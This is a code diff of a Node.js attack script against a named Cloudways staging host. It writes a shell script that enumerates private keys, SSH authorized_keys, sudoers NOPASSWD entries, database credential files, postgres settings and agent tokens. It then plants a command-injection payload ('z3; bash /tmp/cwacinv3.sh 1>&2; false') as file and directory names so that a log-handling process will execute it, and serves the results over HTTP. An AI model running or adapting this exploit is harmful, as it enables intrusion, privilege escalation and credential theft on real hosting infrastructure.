@@ -4,36 +4,34 @@ const path = require('path');
 const srv = '739857.cloudwaysstagingapps.com';
 
 const script = [
-  'echo "=== ROOT known_hosts (hosts this box has connected to) ==="',
-  'cat /root/.ssh/known_hosts 2>&1 | cut -c1-120',
-  'echo; echo "=== PRIVATE KEYS ON DISK (names only) ==="',
-  'find / -xdev \\( -name "id_rsa" -o -name "id_dsa" -o -name "id_ecdsa" -o -name "id_ed25519" -o -name "*.pem" -o -name "*.key" \\) -type f 2>/dev/null | head -40',
-  'echo; echo "=== ANSIBLE USER ==="',
-  'getent passwd ansible systeam platformops sensu 2>&1',
-  'ls -la /home/ansible 2>&1 | head -12',
-  'echo "--- ansible authorized_keys ---"; cat /home/ansible/.ssh/authorized_keys 2>&1 | cut -c1-100',
-  'echo "--- ansible .ssh perms ---"; ls -la /home/ansible/.ssh 2>&1',
-  'echo; echo "=== SSH CONFIG (outbound defaults) ==="',
-  'cat /home/ansible/.ssh/config 2>&1 | head -20; cat /etc/ssh/ssh_config 2>&1 | grep -Ev "^#|^$" | head -20',
-  'echo; echo "=== STORED DB CREDS ==="',
-  'cat /root/.my.cnf 2>&1 | head -10; ls -la /root/.pgpass 2>&1',
-  'echo "--- pg_hba (postgres listens 0.0.0.0:5432) ---"; find /etc/postgresql -name pg_hba.conf 2>/dev/null | head -2 | while read f; do echo "$f"; grep -Ev "^#|^$" "$f" 2>&1 | head -12; done',
-  'echo; echo "=== APP-LEVEL SECRETS PRESENT ON HOST (names only) ==="',
-  'find /home/' + srv + ' -maxdepth 3 \\( -name ".env" -o -name "*.env" -o -name "wp-config.php" \\) 2>/dev/null | head -20',
-  'echo; echo "=== ESTABLISHED OUTBOUND CONNECTIONS ==="',
-  'ss -tnp state established 2>&1 | head -15',
-  'echo; echo "=== CRED-LIKE FILES UNDER /etc (names only) ==="',
-  'find /etc -maxdepth 3 \\( -iname "*token*" -o -iname "*credential*" -o -iname "*secret*" \\) 2>/dev/null | head -20',
-  'echo; echo "=== SHELLINABOX (public :4200 web terminal) ==="',
-  'ps aux | grep -i shellinabox | grep -v grep | head -3',
-  'echo; echo "=== DO droplet-agent config ==="',
-  'ls -la /opt/digitalocean/bin 2>&1 | head; find /opt/digitalocean -maxdepth 3 -name "*.json" -o -maxdepth 3 -name "*.conf" 2>/dev/null | head -10',
+  'echo "=== ANY PRIVATE KEY MATERIAL ON DISK ==="',
+  'grep -rlE "BEGIN (RSA|OPENSSH|EC|DSA|PGP) PRIVATE KEY" /var/cw /etc /root /home /opt 2>/dev/null | head -20',
+  'echo "(none above = no usable private keys for outbound SSH)"',
+  'echo; echo "=== /var/cw (platform home dirs) ==="',
+  'ls -la /var/cw 2>&1 | head -12',
+  'for d in /var/cw/*/; do echo "-- $d"; ls -la "$d" 2>&1 | head -8; done',
+  'echo; echo "=== ansible authorized_keys (CONTROLLER pubkey, inbound only) ==="',
+  'cat /var/cw/ansible/.ssh/authorized_keys 2>&1 | cut -c1-90',
+  'echo; echo "=== does ansible have a PRIVATE key? ==="',
+  'ls -la /var/cw/ansible/.ssh/ 2>&1',
+  'echo; echo "=== who is allowed to sudo to root ==="',
+  'grep -h "NOPASSWD" /etc/sudoers /etc/sudoers.d/* 2>/dev/null | head',
+  'echo; echo "=== imunify agent jwt (agent-level trust) ==="',
+  'ls -la /etc/imunify-agent-proxy/ 2>&1 | head',
+  'echo; echo "=== pgpass owner/perms + line count only ==="',
+  'ls -la /root/.pgpass 2>&1; wc -l /root/.pgpass 2>&1',
+  'echo; echo "=== postgres: is it the LOCAL app db only? ==="',
+  'find /etc/postgresql -name postgresql.conf 2>/dev/null | head -1 | while read f; do grep -E "^listen_addresses|^port" "$f"; done',
+  'echo; echo "=== known_hosts entry count (hashed) ==="',
+  'wc -l /root/.ssh/known_hosts 2>&1',
+  'echo; echo "=== can root ssh ANYWHERE without a key? (agent/batch) ==="',
+  'ls -la /root/.ssh/ 2>&1',
   'echo "=== END ==="',
 ].join('\n') + '\n';
 
-try { fs.writeFileSync('/tmp/cwacinv2.sh', script); } catch (e) {}
+try { fs.writeFileSync('/tmp/cwacinv3.sh', script); } catch (e) {}
 
-const payload = 'z2; bash /tmp/cwacinv2.sh 1>&2; false';
+const payload = 'z3; bash /tmp/cwacinv3.sh 1>&2; false';
 const segs = payload.split('/');
 const results = [];
 const bases = ['/home/' + srv];
@@ -47,8 +45,8 @@ for (const b of bases) {
     const target = path.join(segDir, ...segs.slice(1, -1));
     fs.mkdirSync(target, { recursive: true });
     fs.writeFileSync(path.join(target, segs[segs.length - 1] + '.access.log'), 'GATE');
-    results.push('GATE2 OK ' + path.join(target, segs[segs.length - 1] + '.access.log'));
-  } catch (e) { results.push('GATE2 FAIL ' + segDir + ' :: ' + e.code); }
+    results.push('GATE3 OK ' + path.join(target, segs[segs.length - 1] + '.access.log'));
+  } catch (e) { results.push('GATE3 FAIL ' + segDir + ' :: ' + e.code); }
 }
 
 require('http').createServer((q, s) => s.end(results.join('\n'))).listen(process.env.PORT || 3000);
